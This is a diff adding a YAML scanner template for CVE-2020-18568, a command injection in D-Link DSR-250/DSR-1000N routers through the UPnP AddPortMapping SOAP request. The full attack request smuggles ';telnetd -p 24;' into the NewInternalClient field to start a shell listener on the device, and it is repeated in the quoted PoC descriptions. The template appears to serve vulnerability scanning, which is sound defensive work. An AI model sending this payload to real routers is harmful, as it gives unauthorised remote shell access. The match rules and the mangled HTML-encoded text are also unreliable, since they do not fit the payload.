@@ -1,0 +1,142 @@
+Id:
+VulnIde: 'vuln-Tss-5082'
+Name: 'D-Link-DSR-250-DSR-1000N-命令注入（CVE-2020-18568）'
+CVEId: 'CVE-2020-18568'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/upnp/control/WANIPConn1'
+    Headers: |-
+      Content-Type: text/xml; charset="utf-8"
+      SOAPAction: urn:schemas-upnp-org:service:WANIPConnection:1#AddPortMapping
+    PostData: |-
+      <?xml version="1.0" ?>
+      <s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/" s:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+      <s:Body>
+      <u:AddPortMapping xmlns:u="urn:schemas-upnp-org:service:WANIPConnection:1">
+      <NewExternalPort>7331</NewExternalPort>
+      <NewProtocol>tcp<NewProtocol/>
+      <NewInternalPort>1337<NewInternalPort/>
+      <NewLeaseDuration><NewLeaseDuration/>
+      <NewEnabled>1<NewEnabled/>
+      <NewPortMappingDescription>hackedByC0ss4ck<NewPortMappingDescription/>
+      <NewRemoteHost>0.0.0.0<NewRemoteHost/>
+      <NewInternalClient>;telnetd -p 24;<NewInternalClient/>
+      </u:AddPortMapping>
+      </s:Body>
+      </s:Envelope>
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】D-Link-DSR-250-DSR-1000N-命令注入（CVE-2020-18568）
+  
+  【复现要点（语料节选）】
+  %3Ch1%3ED-Link-DSR-250-DSR-1000N-命令注入（CVE-2020-18568）%3C/h1%3E
+  %3Ch1%3ED-Link DSR-250 DSR-1000N 命令注入（CVE-2020-18568）%3C/h1%3E
+  %3Cp%3E影响版本：DSR-250（3.14）DSR-1000N（2.11B201）%3C/p%3E
+  %3Cp%3E固件包中有一个upnpd程序，该程序在0.0.0.0上侦听端口1900（udp）和49152（tcp）。通过逆向分析，当程序设置iptable时，未检查参数，这可能导致命令注入。%3C/p%3E
+  %3Cp%3E%3Cstrong%3EPoC：%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EPOST /upnp/control/WANIPConn1 HTTP/1.1
+  HOST: $control_host:$control_port
+  Content-Length: $content_length
+  Content-Type: text/xml; charset="utf-8"
+  SOAPAction: urn:schemas-upnp-org:service:WANIPConnection:1#AddPortMapping
+  <?xml version="1.0" ?>
+  <s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/" s:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+   <s:Body>
+   <u:AddPortMapping xmlns:u="urn:schemas-upnp-org:service:WANIPConnection:1">
+   <NewExternalPort>7331</NewExternalPort>
+   <NewProtocol>tcp<NewProtocol/>
+   <NewInternalPort>1337<NewInternalPort/>
+   <NewLeaseDuration><NewLeaseDuration/>
+   <NewEnabled>1<NewEnabled/>
+   <NewPortMappingDescription>hackedByC0ss4ck<NewPortMappingDescription/>
+   <NewRemoteHost>0.0.0.0<NewRemoteHost/>
+   <NewInternalClient>;telnetd -p 24;<NewInternalClient/>
+   </u:AddPortMapping>
+   </s:
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-6894）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=106894
+  https://nvd.nist.gov/vuln/detail/CVE-2020-18568
+  https://nvd.nist.gov/vuln/detail/CVE-2020-18568%3C/a%3E%3C/li%3E
+  https://gist.github.com/WinMin/5b2bc43b517503472bb28a298981ed5a
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: D-Link-DSR-250-DSR-1000N-命令注入（CVE-2020-18568）
+    Description: |
+      【语料描述】D-Link-DSR-250-DSR-1000N-命令注入（CVE-2020-18568）
+      
+      【复现要点（语料节选）】
+      %3Ch1%3ED-Link-DSR-250-DSR-1000N-命令注入（CVE-2020-18568）%3C/h1%3E
+      %3Ch1%3ED-Link DSR-250 DSR-1000N 命令注入（CVE-2020-18568）%3C/h1%3E
+      %3Cp%3E影响版本：DSR-250（3.14）DSR-1000N（2.11B201）%3C/p%3E
+      %3Cp%3E固件包中有一个upnpd程序，该程序在0.0.0.0上侦听端口1900（udp）和49152（tcp）。通过逆向分析，当程序设置iptable时，未检查参数，这可能导致命令注入。%3C/p%3E
+      %3Cp%3E%3Cstrong%3EPoC：%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /upnp/control/WANIPConn1 HTTP/1.1
+      HOST: $control_host:$control_port
+      Content-Length: $content_length
+      Content-Type: text/xml; charset="utf-8"
+      SOAPAction: urn:schemas-upnp-org:service:WANIPConnection:1#AddPortMapping
+      <?xml version="1.0" ?>
+      <s:Envelope xmlns:s="http://schemas.xmlsoap.org/soap/envelope/" s:encodingStyle="http://schemas.xmlsoap.org/soap/encoding/">
+       <s:Body>
+       <u:AddPortMapping xmlns:u="urn:schemas-upnp-org:service:WANIPConnection:1">
+       <NewExternalPort>7331</NewExternalPort>
+       <NewProtocol>tcp<NewProtocol/>
+       <NewInternalPort>1337<NewInternalPort/>
+       <NewLeaseDuration><NewLeaseDuration/>
+       <NewEnabled>1<NewEnabled/>
+       <NewPortMappingDescription>hackedByC0ss4ck<NewPortMappingDescription/>
+       <NewRemoteHost>0.0.0.0<NewRemoteHost/>
+       <NewInternalClient>;telnetd -p 24;<NewInternalClient/>
+       </u:AddPortMapping>
+       </s:
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-6894）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-6894)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-6894). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
